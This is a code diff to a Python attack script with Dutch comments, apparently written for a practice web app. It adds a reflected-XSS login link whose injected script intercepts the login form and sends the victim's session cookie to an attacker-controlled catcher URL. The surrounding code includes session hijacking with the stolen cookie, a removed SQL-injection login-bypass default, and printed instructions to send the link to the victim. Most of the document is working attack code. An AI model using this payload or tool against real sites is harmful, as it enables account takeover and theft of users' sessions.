@@ -23,7 +23,7 @@ import argparse
 import threading
 import time
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
-from urllib.parse import urlparse, parse_qs
+from urllib.parse import urlparse, parse_qs, quote
 
 import requests
 
@@ -114,6 +114,23 @@ def plant_payload(base: str, catcher_url: str, user: str, pwd: str, vector: str)
     return ok
 
 
+def reflected_link(base: str, catcher_url: str) -> str:
+    """Bouw een geprepareerde login-link die de reflected XSS misbruikt.
+
+    De payload onderschept het inloggen (AJAX), en stuurt daarna uitsluitend de
+    session-cookie naar de catcher — het wachtwoord gaat alleen naar de echte app.
+    """
+    payload = (
+        "<script>document.addEventListener('DOMContentLoaded',function(){"
+        "var f=document.querySelector('form[action=\"/login\"]');if(!f)return;"
+        "f.addEventListener('submit',function(e){e.preventDefault();"
+        "fetch('/login',{method:'POST',body:new FormData(f)}).then(function(){"
+        f"new Image().src='{catcher_url}?c='+encodeURIComponent(document.cookie);"
+        "setTimeout(function(){location='/dashboard';},300);});});});</script>"
+    )
+    return f"{base}/?msg={quote(payload)}"
+
+
 def hijack(base: str, cookie_value: str) -> tuple[bool, str]:
     s = requests.Session()
     s.cookies.set("session", cookie_value)
@@ -129,11 +146,11 @@ def main():
     ap.add_argument("--catcher-host", default="localhost",
                     help="host die het SLACHTOFFER kan bereiken (payload-doel)")
     ap.add_argument("--catcher-port", type=int, default=9000)
-    ap.add_argument("--attacker", default="admin' --", help="aanvaller-login (SQLi-bypass)")
-    ap.add_argument("--attacker-pass", default="x")
+    ap.add_argument("--attacker", default="admin", help="aanvaller-login (voor banner/notes-vector)")
+    ap.add_argument("--attacker-pass", default="admin123")
     ap.add_argument("--secret", default="healthbridge2024")
-    ap.add_argument("--vector", choices=["banner", "notes"], default="banner",
-                    help="injectiepunt: banner (login+dashboard) of notes")
+    ap.add_argument("--vector", choices=["reflected", "banner", "notes"], default="reflected",
+                    help="reflected (login-link), banner (stored, login+dashboard) of notes")
     ap.add_argument("--no-plant", action="store_true", help="payload niet opnieuw plaatsen")
     ap.add_argument("--timeout", type=int, default=0, help="max. wachttijd in sec (0 = oneindig)")
     ap.add_argument("--keep", action="store_true", help="blijf luisteren na eerste vangst")
@@ -146,15 +163,19 @@ def main():
     print(f"{_C.C}[1]{_C.X} Catcher luistert op 0.0.0.0:{a.catcher_port} "
           f"(payload-doel: {catcher_url})")
 
-    if not a.no_plant:
-        if not plant_payload(base, catcher_url, a.attacker, a.attacker_pass, a.vector):
-            print(f"{_C.R}[-] Kon payload niet plaatsen — controleer de app.{_C.X}")
-            return 2
-
-    hint = ("en log in — de cookie wordt opgevangen zodra het dashboard laadt"
-            if a.vector == "banner" else "en open 'Berichten' (/notes)")
-    print(f"\n{_C.Y}[3] WACHTEN...{_C.X} Open de app in een browser als een slachtoffer "
-          f"{hint}.")
+    if a.vector == "reflected":
+        link = reflected_link(base, catcher_url)
+        print(f"{_C.C}[2]{_C.X} Reflected-XSS login-link gemaakt — stuur dit naar het slachtoffer:")
+        print(f"    {_C.Y}{link}{_C.X}")
+        hint = "open de bovenstaande link en log in — de cookie wordt opgevangen bij het inloggen"
+    else:
+        if not a.no_plant:
+            if not plant_payload(base, catcher_url, a.attacker, a.attacker_pass, a.vector):
+                print(f"{_C.R}[-] Kon payload niet plaatsen — controleer de app.{_C.X}")
+                return 2
+        hint = ("en log in — de cookie wordt opgevangen zodra het dashboard laadt"
+                if a.vector == "banner" else "en open 'Berichten' (/notes)")
+    print(f"\n{_C.Y}[3] WACHTEN...{_C.X} Speel het slachtoffer in een browser: {hint}.")
     print(f"    {_C.DIM}(Ctrl+C om te stoppen){_C.X}\n")
 
     seen = 0
